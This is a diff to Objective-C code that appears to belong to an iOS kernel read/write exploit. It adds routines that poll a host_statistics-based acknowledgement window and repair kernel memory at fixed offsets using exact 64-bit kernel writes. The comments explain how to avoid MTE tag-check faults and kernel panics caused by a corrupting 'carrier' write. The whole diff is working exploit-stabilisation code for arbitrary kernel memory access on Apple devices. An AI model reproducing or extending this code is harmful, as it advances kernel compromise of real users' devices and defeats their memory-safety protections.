@@ -19,6 +19,8 @@ static const NSUInteger kBulkPollLimit = 524288;
 static const NSUInteger kBulkPointerStabilityReads = 3;
 static const useconds_t kBulkPointerStabilityDelayUS = 20 * 1000;
 static const NSUInteger kBulkPointerVerifyRounds = 3;
+static const NSTimeInterval kBulkPointerSettleBudgetSeconds = 1.0;
+static const NSTimeInterval kFreezeSettleBudgetSeconds = 3.0;
 static const uint64_t kBulkSessionLimitMilliseconds =
     30ULL * 60ULL * 1000ULL;
 #if !KRW_SETUP_ONLY
@@ -102,6 +104,18 @@ static NSData *BulkHostStatisticsCacheCopy(
                          error:(NSError **)error;
 - (BOOL)copyBulkReadAcknowledgedPointer:(uint64_t *)value
                                   error:(NSError **)error;
+- (nullable NSData *)copyBulkReadAcknowledgedWindowWithError:(NSError **)error;
+- (BOOL)settleBulkReadPointer:(uint64_t)expectedPointer
+                        count:(uint32_t)expectedCount
+                       budget:(NSTimeInterval)budgetSeconds
+                          tag:(NSString *)tag
+                        error:(NSError **)error;
+- (BOOL)repairBulkReadPointer:(uint64_t)expectedPointer
+                        count:(uint32_t)expectedCount
+                        error:(NSError **)error;
+- (BOOL)repairableSettle:(uint64_t)expectedPointer
+                   count:(uint32_t)expectedCount
+                   error:(NSError **)error;
 - (BOOL)waitForBulkReadDataPointer:(uint64_t)value
                              error:(NSError **)error;
 #if !KRW_SETUP_ONLY
@@ -371,20 +385,23 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
                 cleanupError.localizedDescription] : @""]
                          code:84 error:error];
     }
-    // The H18 max carrier can touch the neighboring qword. When the primary
-    // cache data pointer sits there, it can lose its MTE tag and the frozen
-    // host_statistics64 copyout below faults in the kernel (Kernel tag check
-    // fault). Read the pointer back through the frozen ack cache (which never
-    // dereferences it) and put the original tagged/static pointer back before
-    // the host statistics call.
-    uint64_t pointerAfterFreeze = 0;
+    // The H18 max carrier can touch the neighboring qwords. The 24B156 panic
+    // pins the disease precisely: the subtype-5 two-map carrier's final mapped
+    // store can land after the load returns and overwrite entry+0x18/+0x20
+    // with a 16-byte carrier structure -- a signed zone pointer plus a small
+    // integer (far was a signed zone pointer, not the signed original; the
+    // copyout count read back 2 instead of 4). A single read-back observes the
+    // clean first store before the late store lands, so settle on ack-window
+    // reads across a three-second budget and repair data and count through the
+    // exact path when the entry is damaged.
     NSError *afterFreezeError = nil;
-    if (![self copyBulkReadAcknowledgedPointer:&pointerAfterFreeze
-                                        error:&afterFreezeError]) {
+    if (![self repairableSettle:originalData
+                          count:(uint32_t)_target.bulkReadCount
+                          error:&afterFreezeError]) {
         NSError *cleanupError = nil;
         BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
         return [self fail:[NSString stringWithFormat:
-            @"bulk primary-cache pointer read after freeze failed: %@; cleanup=%@%@",
+            @"bulk primary-cache pointer settle failed: %@; cleanup=%@%@",
             afterFreezeError.localizedDescription ?: @"unknown",
             cleaned ? @"succeeded" : @"failed",
             cleanupError ? [NSString stringWithFormat:@" (%@)",
@@ -392,29 +409,8 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
                          code:84 error:error];
     }
     [self emit:[NSString stringWithFormat:
-        @"KBULK FREEZE_POINTER observed=%@ expected=%@",
-        KRWHex64(pointerAfterFreeze), KRWHex64(originalData)]];
-    if (pointerAfterFreeze != originalData) {
-        NSError *restoreError = nil;
-        BOOL restored = [self write64ExactAtAddress:primaryPointerField
-                                              value:originalData
-                                              error:&restoreError];
-        if (restored) {
-            restored = [self waitForBulkReadDataPointer:originalData
-                                                  error:&restoreError];
-        }
-        if (!restored) {
-            NSError *cleanupError = nil;
-            BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
-            return [self fail:[NSString stringWithFormat:
-                @"bulk primary-cache pointer restore failed: %@; cleanup=%@%@",
-                restoreError.localizedDescription ?: @"unknown",
-                cleaned ? @"succeeded" : @"failed",
-                cleanupError ? [NSString stringWithFormat:@" (%@)",
-                    cleanupError.localizedDescription] : @""]
-                             code:84 error:error];
-        }
-    }
+        @"KBULK FREEZE_POINTER settled=%@ count=%lu",
+        KRWHex64(originalData), (unsigned long)_target.bulkReadCount]];
     NSData *frozen = BulkHostStatisticsCacheCopy(
         _target.bulkReadFlavor, _target.bulkReadCount, 1,
         &hostReturn, &hostCount);
@@ -466,6 +462,115 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     memcpy(&observed, snapshot.bytes, sizeof(observed));
     if (value) *value = observed;
     return YES;
+}
+
+// Full ack snapshot: bytes 0-7 are the primary entry's data pointer, bytes
+// 8-11 its entry count. The count catches the late-store damage the max
+// carrier does to the neighbor qword (24B156 panic: count read back 2, not 4).
+- (nullable NSData *)copyBulkReadAcknowledgedWindowWithError:(NSError **)error {
+    if (!_bulk.active || _bulk.ackControl == 0 ||
+        _target.bulkReadAckFlavor == 0 ||
+        _target.bulkReadAckCount == 0) {
+        [self fail:@"bulk acknowledgement window requested without a cache"
+                         code:85 error:error];
+        return nil;
+    }
+    if (_bulk.pointerPollCount >= kBulkPollLimit) {
+        [self fail:@"bulk acknowledgement poll limit reached"
+                         code:85 error:error];
+        return nil;
+    }
+    kern_return_t hostReturn = KERN_FAILURE;
+    mach_msg_type_number_t hostCount = 0;
+    NSData *snapshot = BulkHostStatisticsCacheCopy(
+        _target.bulkReadAckFlavor, _target.bulkReadAckCount, 1,
+        &hostReturn, &hostCount);
+    ++_bulk.pointerPollCount;
+    if (!snapshot ||
+        snapshot.length != (size_t)_target.bulkReadAckCount * sizeof(uint32_t)) {
+        [self fail:[NSString stringWithFormat:
+            @"bulk acknowledgement window copy failed kr=0x%x count=%u",
+            hostReturn, hostCount] code:85 error:error];
+        return nil;
+    }
+    return snapshot;
+}
+
+// Settles the primary entry after a max-carrier write: poll the ack window
+// (data pointer + entry count) for the full budget. The subtype-5 two-map
+// carrier's final mapped store can land after the load returns, so an early
+// return on the first agreeing reads would miss a late store; instead the
+// loop runs the whole budget and the first mismatch returns NO (the caller
+// repairs). A clean full-budget pass returns YES. The mismatch line emits the
+// observed state, so the next run's log times the delay and shows the damage.
+- (BOOL)settleBulkReadPointer:(uint64_t)expectedPointer
+                        count:(uint32_t)expectedCount
+                       budget:(NSTimeInterval)budgetSeconds
+                          tag:(NSString *)tag
+                        error:(NSError **)error {
+    const CFAbsoluteTime deadline =
+        CFAbsoluteTimeGetCurrent() + budgetSeconds;
+    while (CFAbsoluteTimeGetCurrent() < deadline) {
+        NSData *snap = [self copyBulkReadAcknowledgedWindowWithError:error];
+        if (!snap) return NO;
+        uint64_t observedPointer = 0;
+        uint32_t observedCount = 0;
+        memcpy(&observedPointer, snap.bytes, sizeof(observedPointer));
+        memcpy(&observedCount, (const uint8_t *)snap.bytes + 8,
+               sizeof(observedCount));
+        if (observedPointer != expectedPointer ||
+            observedCount != expectedCount) {
+            [self emit:[NSString stringWithFormat:
+                @"KBULK %@_SETTLE mismatch observed=%@ count=%u expected=%@ count=%u",
+                tag, KRWHex64(observedPointer), observedCount,
+                KRWHex64(expectedPointer), expectedCount]];
+            return NO;
+        }
+        usleep(kBulkPointerStabilityDelayUS);
+    }
+    return YES;
+}
+
+// Repairs a damaged primary entry through the direct exact path (proven on
+// iPad: the ack redirect uses it) and re-settles.
+- (BOOL)repairBulkReadPointer:(uint64_t)expectedPointer
+                        count:(uint32_t)expectedCount
+                        error:(NSError **)error {
+    BOOL ok = [self write64ExactAtAddress:_bulk.control + 0x18
+                                    value:expectedPointer
+                                    error:error];
+    if (ok) {
+        ok = [self write64ExactAtAddress:_bulk.control + 0x20
+                                   value:(uint64_t)expectedCount
+                                   error:error];
+    }
+    if (ok) {
+        ok = [self settleBulkReadPointer:expectedPointer
+                                   count:expectedCount
+                                  budget:kBulkPointerSettleBudgetSeconds
+                                     tag:@"REPAIR"
+                                   error:error];
+    }
+    return ok;
+}
+
+// Settle-then-repair: the freeze path's entry point. A mismatch during the
+// first settle means the late store landed; repair through the exact path and
+// re-settle. Returns the final state.
+- (BOOL)repairableSettle:(uint64_t)expectedPointer
+                   count:(uint32_t)expectedCount
+                   error:(NSError **)error {
+    if ([self settleBulkReadPointer:expectedPointer
+                              count:expectedCount
+                             budget:kFreezeSettleBudgetSeconds
+                                tag:@"FREEZE"
+                              error:error]) {
+        return YES;
+    }
+    [self emit:@"KBULK FREEZE_SETTLE repairing"];
+    return [self repairBulkReadPointer:expectedPointer
+                                 count:expectedCount
+                                 error:error];
 }
 
 - (BOOL)waitForBulkReadDataPointer:(uint64_t)value
@@ -558,19 +663,22 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
 - (BOOL)confirmBulkReadPointerForCopyout:(NSError **)error {
     for (NSUInteger attempt = 0; attempt < kBulkPointerVerifyRounds;
          ++attempt) {
+        NSData *snap = [self copyBulkReadAcknowledgedWindowWithError:error];
+        if (!snap) return NO;
         uint64_t observed = 0;
-        NSError *readError = nil;
-        if (![self copyBulkReadAcknowledgedPointer:&observed
-                                             error:&readError]) {
-            return NO;
-        }
-        if (observed == _bulk.currentData) {
+        uint32_t observedCount = 0;
+        memcpy(&observed, snap.bytes, sizeof(observed));
+        memcpy(&observedCount, (const uint8_t *)snap.bytes + 8,
+               sizeof(observedCount));
+        if (observed == _bulk.currentData &&
+            observedCount == (uint32_t)_target.bulkReadCount) {
             return YES;
         }
         [self emit:[NSString stringWithFormat:
-            @"KBULK RETARGET_VERIFY attempt=%lu observed=%@ expected=%@",
-            (unsigned long)attempt, KRWHex64(observed),
-            KRWHex64(_bulk.currentData)]];
+            @"KBULK RETARGET_VERIFY attempt=%lu observed=%@ count=%u expected=%@ count=%lu",
+            (unsigned long)attempt, KRWHex64(observed), observedCount,
+            KRWHex64(_bulk.currentData),
+            (unsigned long)_target.bulkReadCount]];
         _bulk.pointerUncertain = YES;
         KRWModelLoadResult *zeroResult = nil;
         KRWModelLoadResult *maxResult = nil;
@@ -583,6 +691,13 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
             [self write64ExactAtAddress:_bulk.control + 0x18
                                   value:_bulk.currentData
                                   error:error];
+        if (issued) {
+            // Repair the count alongside the pointer when the late store
+            // damaged it (24B156: count 4 -> 2).
+            issued = [self write64ExactAtAddress:_bulk.control + 0x20
+                                           value:(uint64_t)_target.bulkReadCount
+                                           error:error];
+        }
         if (issued &&
             ![self waitForBulkReadDataPointer:_bulk.currentData
                                         error:error]) {
